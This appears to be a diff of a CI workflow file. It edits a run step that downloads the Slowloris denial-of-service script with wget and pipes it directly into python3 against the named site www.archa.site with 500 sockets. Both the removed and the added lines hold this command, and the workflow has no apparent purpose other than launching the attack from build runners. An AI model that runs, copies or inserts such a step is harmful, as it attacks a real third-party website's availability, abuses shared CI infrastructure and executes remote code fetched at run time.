@@ -7,5 +7,4 @@ jobs:
       
 -run: sudo apt-get update
 -run: sudo apt-get install -y wget
--run: wget -qO-
-https://raw.githubusercontent.com/gkbrk/slowloris/master/slowloris.py | python3 - www.archa.site -s 500
+-run: wget -qO-https://raw.githubusercontent.com/gkbrk/slowloris/master/slowloris.py | python3 - www.archa.site -s 500
